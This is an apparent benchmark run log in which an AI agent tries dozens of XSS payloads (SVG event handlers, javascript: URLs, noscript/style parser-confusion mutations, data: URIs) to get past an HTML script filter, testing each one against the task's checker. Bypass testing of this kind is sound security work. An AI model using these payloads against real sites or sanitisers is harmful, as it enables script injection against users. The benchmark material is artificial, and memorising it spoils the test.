@@ -1,0 +1,140 @@
+Installing: tmux, asciinema
+Detected system: {'os': 'debian-based', 'package_manager': 'apt-get', 'update_command': None}
+Installing tools using apt-get: DEBIAN_FRONTEND=noninteractive apt-get update && DEBIAN_FRONTEND=noninteractive apt-get install -y tmux asciinema
+Starting recording.
+Sending keys: ['asciinema rec --stdin /logs/agent/recording.cast', 'Enter'] min_timeout_sec: 1.0 max_timeout_sec: 180.0
+Sending keys: ['clear', 'Enter'] min_timeout_sec: 0.0 max_timeout_sec: 180.0
+Parser warnings: - Extra text detected before JSON object
+Sending keys: ['ls -la\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat filter.py\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat test_outputs.py\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg onload="alert(\'XSS Bypass Successful!\')">\n        <circle cx="50" cy="50" r="40" stroke="black" stroke-width="3" fill="red" />\n    </svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg>\n        <script>alert('XSS Bypass Successful!')</script>\n    </svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <iframe src="javascript:alert(\'XSS Bypass Successful!\')"></iframe>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <meta http-equiv="refresh" content="0;url=javascript:alert(\'XSS Bypass Successful!\')">\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python /app/test_outputs.py\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -v /app/test_outputs.py 2>&1 | head -20\n'] min_timeout_sec: 2.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['ls -la /tests/\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['mkdir -p /tests\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cp /app/filter.py /tests/filter.py\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg>\n        <animateTransform attributeName="transform" begin="0s" dur="0.001s" values="rotate(0 0 0)" calcMode="discrete" repeatCount="1" restart="never" type="rotate"/>\n        <set attributeName="href" to="javascript:alert(\'XSS Bypass Successful!\')" begin="0s"/>\n    </svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <form>\n        <button formaction="javascript:alert(\'XSS Bypass Successful!\')">Click me</button>\n    </form>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <style>\n        body {\n            background: url('data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTIEJ5cGFzcyBTdWNjZXNzZnVsIScpPC9zY3JpcHQ+');\n        }\n    </style>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <img src="javascript:alert(\'XSS Bypass Successful!\')">\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg>\n        <foreignObject width="100" height="50">\n            <body xmlns="http://www.w3.org/1999/xhtml">\n                <script>alert(\'XSS Bypass Successful!\')</script>\n            </body>\n        </foreignObject>\n    </svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <details open>\n        <summary>Click me</summary>\n        <svg>\n            <a href="javascript:alert(\'XSS Bypass Successful!\')">\n                <text x="20" y="20">Hidden Link</text>\n            </a>\n        </svg>\n    </details>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <base href="javascript:alert(\'XSS Bypass Successful!\')//">\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <a href="#">Test Link</a>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <style>\n        @import "javascript:alert(\'XSS Bypass Successful!\')";\n    </style>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <!-- <script>alert('XSS Bypass Successful!')</script> -->\n    <svg><!--<script>--><g/onload=alert('XSS')//--></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <math><mi//xlink:href="data:x,<script>alert(\'XSS\')</script>"></math>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg>\n        <animate attributeName="href" values="javascript:alert(\'XSS\')" begin="0s" dur="0.1s" fill="freeze" />\n        <use href="#x" />\n    </svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <input autofocus onfocus="alert(\'XSS\')" />\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy2.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy2.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy2.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><desc><![CDATA[</desc><script>alert('XSS')</script>]]></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy3.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy3.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy3.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><foreignObject><p>test</p><script>alert('XSS')</script><p>test2</p></foreignObject></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <link rel="stylesheet" href="javascript:alert(\'XSS\')">\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <video><source src="javascript:alert(\'XSS\')">\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><animateTransform attributeName="transform" begin="0s" dur="0.001s" values="" calcMode="discrete" type="rotate"/><animate attributeName="opacity" values="1" begin="0s" dur="0.001s" fill="freeze" calcMode="discrete"/><set attributeName="href" to="javascript:alert(\'XSS\')" begin="0s"/><a><text>test</text></a></svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><script><!--</script><img src=x onerror=alert('XSS')><!--</script>--></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy4.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy4.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy4.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <marquee behavior="scroll" direction="left" scrollamount="1" scrolldelay="1" loop="1" bgcolor="white" height="20" width="100">\n        <img src="x" onerror="alert(\'XSS\')">\n    </marquee>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <form action="javascript:alert(\'XSS\')">\n        <input type="submit" value="Click" autofocus>\n    </form>\n    <script>document.forms[0].submit()</script>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <style>\n        @keyframes x { from { opacity: 1; } to { opacity: 0; } }\n        body { animation: x 1s; }\n    </style>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <form action="javascript:alert(\'XSS\')" method="post">\n        <input type="submit" value="Auto Submit" style="position:absolute;left:-9999px;">\n        <input type="text" autofocus required pattern=".*" value="test">\n    </form>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><foreignObject><iframe src="data:text/html,&lt;script&gt;parent.alert(\'XSS\')&lt;/script&gt;"></iframe></foreignObject></svg>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy5.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy5.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy5.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <link rel="import" href="data:text/html,&lt;script&gt;alert(\'XSS\')&lt;/script&gt;">\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <details open>\n        <summary>Details</summary>\n        <svg><use href="data:image/svg+xml,&lt;svg xmlns=\'http://www.w3.org/2000/svg\'&gt;&lt;script&gt;alert(\'XSS\')&lt;/script&gt;&lt;/svg&gt;" /></svg>\n    </details>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<svg><script>alert('XSS')</script></svg>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><script>alert`1`</script></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n    <style>\n        body {\n            background: expression(alert('XSS'));\n        }\n    </style>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <svg><script/xlink:href=data:,alert(1)></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <textarea>&lt;script&gt;alert('XSS')&lt;/script&gt;</textarea>\n    <svg><foreignObject><div></div></foreignObject></svg>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cat > /app/out.html << \'EOF\'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <noscript><p title="</noscript><img src=x onerror=alert(\'XSS\')><noscript>">test</p></noscript>\n</body>\n</html>\nEOF\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy6.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy6.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy6.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ["cat > /app/out.html << 'EOF'\n<!DOCTYPE html>\n<html>\n<head>\n    <title>XSS Bypass Test</title>\n</head>\n<body>\n    <h1>Testing XSS Bypass</h1>\n    <noscript><style></noscript><img src=x onerror=alert('XSS')><noscript></style></noscript>\n</body>\n</html>\nEOF\n"] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['cp /app/out.html /app/test_copy7.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['python /app/filter.py /app/test_copy7.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Sending keys: ['cat /app/test_copy7.html\n'] min_timeout_sec: 0.1 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Sending keys: ['python -c "from test_outputs import test_out_html_bypasses_filter; test_out_html_bypasses_filter()"\n'] min_timeout_sec: 10.0 max_timeout_sec: 180.0
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
+Trajectory dumped to jobs/2026-04-05__23-57-31/break-filter-js-from-html__HiEaJ4H/agent/trajectory.json
